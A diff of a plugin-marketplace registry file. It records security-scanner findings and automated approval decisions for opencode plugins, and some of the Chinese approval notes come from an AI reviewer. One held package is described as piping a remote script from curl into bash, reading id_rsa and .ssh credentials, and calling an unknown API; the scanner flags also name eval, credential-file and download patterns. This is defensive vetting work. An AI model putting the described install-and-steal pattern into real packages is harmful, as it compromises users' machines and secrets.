+          "literal-ip:package/dist/cli/index-y5x40azg.js — L88742: description: \"DB::raw(), whereRaw(), selectRaw(), orderByRaw(), or havingRaw() with concatenated u…",
+          "obfuscation:package/dist/cli/index-y5x40azg.js — L33124: const empty = await _internals36.commitEmptyRetrieval(directory, {",
+          "credential-read:package/dist/cli/index-y5x40azg.js — L7576: \".npmrc\",",
+          "child-process:package/dist/cli/index-y5x40azg.js — L5585: import { spawnSync } from \"child_process\";",
           "network-call:package/dist/index.js — L1474: …(\"-\"))downloadOutputEmit(results,suffixNodes[i+1],path67,0,\"curl -o\")}else if(word.startsWith(\"-o\")&&word.length>2)downloadOutputEmit(results,suf…",
           "literal-ip:package/dist/index.js — L2082: …viewResultReceipt?4:typedTerminal?current.schemaVersion===4?4:3:current.schemaVersion===1?2:current.schemaVersion,status:transition.status,updat…",
           "obfuscation:package/dist/index.js — L73: …ator?.userAgent?.includes(\"Cloudflare\"))return!1;try{return new Function(\"\"),!0}catch(_){return!1}});propertyKeyTypes=new Set([\"string\",\"number\",\"symbol…",
           "base64-blob:package/dist/index.js — L73: …el[1])}function base64ToUint8Array(base64){let binaryString=atob(base64),bytes=new Uint8Array(binaryString.length);for(let i=0;i<binaryString.len…",
           "credential-read:package/dist/index.js — L1427: …rc/hooks/index.ts\",\"turbo.json\",\"nx.json\",\"packageManager\",\".npmrc\",\".nvmrc\",\".node-version\"],DEFAULT_PROTECTED_PATTERNS=[\"guardrail\",\"delegation\"…",
           "child-process:package/dist/index.js — L134: …,platform:()=>process.platform}});import{spawn as nodeSpawn,spawnSync as nodeSpawnSync}from\"node:child_process\";import*as fsSync2 from\"node:fs\";impor…",
-          "obfuscation:package/dist/cli/server-9dv7hv9e.js — L3042: const makeValidate = new Function(`${names_1.default.self}`, `${names_1.default.scope}`, sourceCode);",
-          "base64-blob:package/dist/cli/server-9dv7hv9e.js — L7956: const decoded = JSON.parse(atob(base64));",
-          "child-process:package/dist/cli/server-9dv7hv9e.js — L26981: import * as child_process from \"child_process\";",
+          "obfuscation:package/dist/cli/server-rhsgkr6q.js — L3042: const makeValidate = new Function(`${names_1.default.self}`, `${names_1.default.scope}`, sourceCode);",
+          "base64-blob:package/dist/cli/server-rhsgkr6q.js — L7956: const decoded = JSON.parse(atob(base64));",
+          "child-process:package/dist/cli/server-rhsgkr6q.js — L26981: import * as child_process from \"child_process\";",
           "prepare-script:package/package.json — L113: \"prepare\": \"bun run build\",",
           "child-process:package/.opencode/skills/issue-tracer/scripts/rebind-identities.mjs — L1: import { execFileSync } from 'node:child_process';",
           "child-process:package/.opencode/skills/issue-tracer/scripts/github-api.sh — L12: const { spawnSync } = require(\"node:child_process\");",
@@ -339578,9 +339452,9 @@
           "binary-blob:package/dist/lang/grammars/tree-sitter-typescript.wasm"
         ],
         "redFlags": [
-          "credential-read:package/dist/cli/index-4kcg0pmf.js — L7576: \".npmrc\",",
+          "obfuscation:package/dist/cli/index-0b01apn8.js — L315: …eplace(/^(?:[A-Za-z_][A-Za-z0-9_]*=\\S+\\s+)+/, \"\").replace(/^eval(?:\\s+--)?\\s+[\"']?/, \"\").replace(/[\"']\\s*$/, \"\").replace(/^\\$\\(\\s*/, \"\").replace(…",
           "obfuscation:package/dist/cli/index-7ryh498h.js — L2322: ASM_CONSTS[start] = eval(func);",
-          "obfuscation:package/dist/cli/index-gr107r8d.js — L315: …eplace(/^(?:[A-Za-z_][A-Za-z0-9_]*=\\S+\\s+)+/, \"\").replace(/^eval(?:\\s+--)?\\s+[\"']?/, \"\").replace(/[\"']\\s*$/, \"\").replace(/^\\$\\(\\s*/, \"\").replace(…"
+          "credential-read:package/dist/cli/index-y5x40azg.js — L7576: \".npmrc\","
         ],
         "pluginModule": true,
         "skillPayload": true
@@ -339589,143 +339463,16 @@
         "status": "verified",
         "level": "load",
         "opencodeVersion": "2.5.1",
-        "verifiedAt": "2026-12-14T23:51:12.451Z",
-        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49423206534/job/152129083835",
-        "integrity": "sha512-tQKHdjYJNCG8IL/p7T8FZW/y0G0LjLCprrNkPL4AAMcgt9dTIRz66Wl85P6uzJuwABu6RMH7dlY2lX67A2Po3g==",
+        "verifiedAt": "2026-12-15T22:03:05.608Z",
+        "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49658310583/job/152950149844",
+        "integrity": "sha512-52eYkRxkD121Eh+n8wJe09xnp+QcGEIKyzGoVbtLA+lyxzxqLPx/Y3y3bcsssNaD7PALb8iy2/zPNfDQe2b6zw==",
         "harnessGen": 6
       },
       "compat": {
         "engines": "bun >=1.3.13; node >=22.13",
         "peer": "@xenova/transformers@^2.17.2"
       },
-      "approval": "approved",
-      "pendingUpdate": {
-        "version": "7.207.14",
-        "capabilities": {
-          "scannedAt": "2026-12-15T21:30:24.984Z",
-          "rulesetVersion": "r14",
-          "findings": [
-            "binary-blob:package/binaries/win32-arm64/swarm-sandbox-runner.exe",
-            "child-process:package/dist/cli/auto-checkpoint-366sadbe.js — L41: import * as child_process from \"child_process\";",
-            "child-process:package/dist/cli/index-0088g24e.js — L35: import { execFile } from \"child_process\";",
-            "obfuscation:package/dist/cli/index-0b01apn8.js — L315: …eplace(/^(?:[A-Za-z_][A-Za-z0-9_]*=\\S+\\s+)+/, \"\").replace(/^eval(?:\\s+--)?\\s+[\"']?/, \"\").replace(/[\"']\\s*$/, \"\").replace(/^\\$\\(\\s*/, \"\").replace(…",
-            "child-process:package/dist/cli/index-1s76p1ds.js — L28: import { spawnSync } from \"child_process\";",
-            "child-process:package/dist/cli/index-7ezpvrn9.js — L74: import * as child_process2 from \"child_process\";",
-            "network-call:package/dist/cli/index-7ryh498h.js — L1410: bytes = fetch(input).then((response) => response.arrayBuffer().then((buffer) => {",
-            "obfuscation:package/dist/cli/index-7ryh498h.js — L2322: ASM_CONSTS[start] = eval(func);",
-            "base64-blob:package/dist/cli/index-9nyqt3kb.js — L1155: const binaryString = atob(base64);",
-            "child-process:package/dist/cli/index-d5pfx6t2.js — L1838: import { execFileSync } from \"child_process\";",
-            "obfuscation:package/dist/cli/index-fjhkcyaq.js — L1153: \"Confirm no eval(), exec(), or shell_exec() with user-controlled input\",",
-            "child-process:package/dist/cli/index-fjhkcyaq.js — L1153: \"Confirm no eval(), exec(), or shell_exec() with user-controlled input\",",
-            "child-process:package/dist/cli/index-g99q541b.js — L27: import * as child_process from \"child_process\";",
-            "obfuscation:package/dist/cli/index-jdd154nf.js — L2009: async function commitEmptyRetrieval(directory, input) {",
-            "base64-blob:package/dist/cli/index-n78tfgwq.js — L621: const binaryString = atob(base64);",
-            "child-process:package/dist/cli/index-qbxk2rn6.js — L9: spawnSync as nodeSpawnSync",
-            "child-process:package/dist/cli/index-qd0d4das.js — L59: import { spawnSync } from \"child_process\";",
-            "child-process:package/dist/cli/index-sp2cxpaq.js — L99: import { spawnSync } from \"child_process\";",
-            "network-call:package/dist/cli/index-y5x40azg.js — L18290: …downloadOutputEmit(results, suffixNodes[i + 1], path17, 0, \"curl -o\");",
-            "literal-ip:package/dist/cli/index-y5x40azg.js — L88742: description: \"DB::raw(), whereRaw(), selectRaw(), orderByRaw(), or havingRaw() with concatenated u…",
-            "obfuscation:package/dist/cli/index-y5x40azg.js — L33124: const empty = await _internals36.commitEmptyRetrieval(directory, {",
-            "credential-read:package/dist/cli/index-y5x40azg.js — L7576: \".npmrc\",",
-            "child-process:package/dist/cli/index-y5x40azg.js — L5585: import { spawnSync } from \"child_process\";",
-            "network-call:package/dist/index.js — L1474: …(\"-\"))downloadOutputEmit(results,suffixNodes[i+1],path67,0,\"curl -o\")}else if(word.startsWith(\"-o\")&&word.length>2)downloadOutputEmit(results,suf…",
-            "literal-ip:package/dist/index.js — L2082: …viewResultReceipt?4:typedTerminal?current.schemaVersion===4?4:3:current.schemaVersion===1?2:current.schemaVersion,status:transition.status,updat…",
-            "obfuscation:package/dist/index.js — L73: …ator?.userAgent?.includes(\"Cloudflare\"))return!1;try{return new Function(\"\"),!0}catch(_){return!1}});propertyKeyTypes=new Set([\"string\",\"number\",\"symbol…",
-            "base64-blob:package/dist/index.js — L73: …el[1])}function base64ToUint8Array(base64){let binaryString=atob(base64),bytes=new Uint8Array(binaryString.length);for(let i=0;i<binaryString.len…",
-            "credential-read:package/dist/index.js — L1427: …rc/hooks/index.ts\",\"turbo.json\",\"nx.json\",\"packageManager\",\".npmrc\",\".nvmrc\",\".node-version\"],DEFAULT_PROTECTED_PATTERNS=[\"guardrail\",\"delegation\"…",
-            "child-process:package/dist/index.js — L134: …,platform:()=>process.platform}});import{spawn as nodeSpawn,spawnSync as nodeSpawnSync}from\"node:child_process\";import*as fsSync2 from\"node:fs\";impor…",
-            "obfuscation:package/dist/cli/server-rhsgkr6q.js — L3042: const makeValidate = new Function(`${names_1.default.self}`, `${names_1.default.scope}`, sourceCode);",
-            "base64-blob:package/dist/cli/server-rhsgkr6q.js — L7956: const decoded = JSON.parse(atob(base64));",
-            "child-process:package/dist/cli/server-rhsgkr6q.js — L26981: import * as child_process from \"child_process\";",
-            "prepare-script:package/package.json — L113: \"prepare\": \"bun run build\",",
-            "child-process:package/.opencode/skills/issue-tracer/scripts/rebind-identities.mjs — L1: import { execFileSync } from 'node:child_process';",
-            "child-process:package/.opencode/skills/issue-tracer/scripts/github-api.sh — L12: const { spawnSync } = require(\"node:child_process\");",
-            "child-process:package/dist/plan/auto-checkpoint.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/git/branch.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/sandbox/linux/bubblewrap-executor.d.ts — L42: * Uses spawnSync to probe synchronously without throwing.",
-            "child-process:package/dist/utils/bun-compat.d.ts — L6: * `Bun.spawn`, `Bun.spawnSync`, and `Bun.hash` directly. OpenCode's plugin",
-            "child-process:package/dist/sandbox/capability-probe.d.ts — L12: import { spawnSync } from 'node:child_process';",
-            "child-process:package/dist/tools/checkpoint.d.ts — L19: * convention) so a test that mocks `node:child_process` wholesale to drive",
-            "child-process:package/dist/tools/co-change-analyzer.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/epic/cochange-source.d.ts — L29: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/lang/default-backend.d.ts — L57: * `child_process.spawn` rejects a batch file outright (EINVAL), and although",
-            "child-process:package/dist/tools/diff-summary.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/build/discovery.d.ts — L37: spawnSyncImpl: typeof bunSpawnSync;",
-            "child-process:package/dist/db/driver-parity.d.ts — L19: *   rebuilds it from connection-level counters after exec(). `.changes` is",
-            "child-process:package/dist/mutation/engine.d.ts — L1: import { spawnSync } from 'node:child_process';",
-            "child-process:package/dist/utils/gh-executable.d.ts — L49: import { spawnSync } from 'node:child_process';",
-            "child-process:package/dist/utils/git-executable.d.ts — L80: import { spawnSync } from 'node:child_process';",
-            "child-process:package/dist/commands/git-status-read.d.ts — L7: * Replaces the private blocking `spawnSync` wrappers that collapsed every",
-            "child-process:package/dist/utils/glab-executable.d.ts — L28: import { spawnSync } from 'node:child_process';",
-            "obfuscation:package/dist/hooks/knowledge-receipt-ledger.d.ts — L261: export declare function commitEmptyRetrieval(directory: string, input: Omit<CommitDisplayedMembershipInput, 'entries'>): Prom…",
-            "child-process:package/.opencode/skills/swarm-ci-monitor/scripts/observe-ci.ts — L1: import { execFileSync } from 'node:child_process';",
-            "child-process:package/dist/git/pr.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/sandbox/win32/restricted-environment-executor.d.ts — L22: * Uses spawnSync to probe synchronously without throwing.",
-            "obfuscation:package/dist/tools/repo-graph/retrieval-router.d.ts — L53: export declare function classifyRetrieval(question: string): {",
-            "child-process:package/dist/hooks/review-receipt-scope.d.ts — L18: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/hooks/reviewer-scope-lifecycle.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/sandbox/win32/runner-client.d.ts — L12: import { spawn, spawnSync } from 'node:child_process';",
-            "child-process:package/dist/sandbox/macos/sandbox-exec-executor.d.ts — L4: * Wraps shell commands with sandbox-exec(8) to enforce file-write containment.",
-            "child-process:package/dist/tools/sast-baseline.d.ts — L193: * `exec(cmd)` line absorbs exactly one current `exec(cmd)` line; a second",
-            "child-process:package/dist/hooks/semantic-diff-injection.d.ts — L10: import * as child_process from 'node:child_process';",
-            "network-call:package/dist/hooks/shell-write-detect.d.ts — L214: * `builtin curl …`) bash errors \"not a shell builtin\" and runs nothing, so",
-            "child-process:package/dist/hooks/spawn-helper.d.ts — L1: import * as child_process from 'node:child_process';",
-            "child-process:package/dist/db/sqlite-loader.d.ts — L47: exec(sql: string): void;",
-            "child-process:package/dist/utils/transient-retry.d.ts — L22: * (e.g. spawnSync call sites).",
-            "child-process:package/dist/commands/_shared/url-security.d.ts — L1: import * as child_process from 'node:child_process';",
-            "network-call:package/dist/services/version-check.d.ts — L32: …nly dependency-injection seam. Production reads `_internals.fetch(...)`",
-            "child-process:package/dist/utils/windows-batch.d.ts — L6: * hardening `child_process.spawn` rejects a `.cmd`/`.bat` target with EINVAL",
-            "child-process:package/dist/background/workspace-snapshot.d.ts — L1: import * as child_process from 'node:child_process';",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-bash.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-c-sharp.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-cpp.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-css.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-go.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-ini.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-java.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-javascript.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-kotlin.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-python.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-regex.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-ruby.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-rust.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-swift.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-tsx.wasm",
-            "binary-blob:package/dist/lang/grammars/tree-sitter-typescript.wasm"
-          ],
-          "redFlags": [
-            "obfuscation:package/dist/cli/index-0b01apn8.js — L315: …eplace(/^(?:[A-Za-z_][A-Za-z0-9_]*=\\S+\\s+)+/, \"\").replace(/^eval(?:\\s+--)?\\s+[\"']?/, \"\").replace(/[\"']\\s*$/, \"\").replace(/^\\$\\(\\s*/, \"\").replace(…",
-            "obfuscation:package/dist/cli/index-7ryh498h.js — L2322: ASM_CONSTS[start] = eval(func);",
-            "credential-read:package/dist/cli/index-y5x40azg.js — L7576: \".npmrc\","
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "load",
-          "opencodeVersion": "2.5.1",
-          "verifiedAt": "2026-12-15T22:03:05.608Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/49658310583/job/152950149844",
-          "integrity": "sha512-52eYkRxkD121Eh+n8wJe09xnp+QcGEIKyzGoVbtLA+lyxzxqLPx/Y3y3bcsssNaD7PALb8iy2/zPNfDQe2b6zw==",
-          "harnessGen": 6
-        },
-        "features": [
-          "server"
-        ],
-        "compat": {
-          "engines": "bun >=1.3.13; node >=22.13",
-          "peer": "@xenova/transformers@^2.17.2"
-        },
-        "contains": [
-          "plugin",
-          "skill"
-        ],
-        "integrity": "sha512-52eYkRxkD121Eh+n8wJe09xnp+QcGEIKyzGoVbtLA+lyxzxqLPx/Y3y3bcsssNaD7PALb8iy2/zPNfDQe2b6zw==",
-        "publishedAt": "2026-12-15T19:31:59.569Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-15T21:30:24.984Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "opencode-system-monitor",
@@ -348730,7 +348477,7 @@
         "engines": "node >=18.0.0"
       },
       "approval": "pending",
-      "approvalReason": "awaiting-review"
+      "approvalReason": "实测：装上了但宿主加载失败（verify load 级）：插件模块无法被宿主加载（初始化抛错或导出不符契约——常见于未适配当前 opencode 版本） — failed to load plugin — Cause([Fail(PluginModule.LoadError: Plugin must export a default definition with an id and an effect or setup function. (cause: SchemaError(Missing key\\n  at [\\\"default\\\"][\\\"id\\\"]\\nMissing key\\n  at [\\\"default\\\"][\\\"id\\\"])))])"
     },
     {
       "name": "opencode2-tps",
@@ -352759,8 +352506,8 @@
         "level": "install"
       },
       "compat": {},
-      "approval": "approved",
-      "approvalReason": "AI 二审坐实指控，自动结案扣押（concern-look oneshot）：先审查版本：仓库确实存在该 delta，但仅凭 HEAD 漂移与 payload 截断这一覆盖性陈述不足以证明新增包/命令含恶意行为，需验证 agent-count 与 /forge-prune 是否实际存在于可获取的源码中。"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：红旗在案，AI 判 concern：扫描器已标记 repo-moved-since-release（仓库在发布后已迁移/更名），且 tarball 超过 32MB 导致包内容提取失败——无法看到任何源码，只能依赖零散扫描片段，无法验证实际行为"
     },
     {
       "name": "iron-horse-opencode",
@@ -427358,8 +427105,8 @@
       "compat": {
         "engines": "node >=22.13.0"
       },
-      "approval": "approved",
-      "approvalReason": "awaiting-review"
+      "approval": "pending",
+      "approvalReason": "升级自动门禁扣押：红旗在案，AI 判 concern：该包在 .claude/commands 的 create-test-repo.md 中嵌入了 postCreateCommand 安装管道（curl -fsSL 外部脚本后 pipe 给 bash），并读取 id_rsa/.ssh 等凭证文件，同时存在发往未知 API_URL 的网络调用，且仓库已移动、内容提取失败，与声明的“架构治理”不符。"
     },
     {
       "name": "tractorjuice/arckit-opencode",
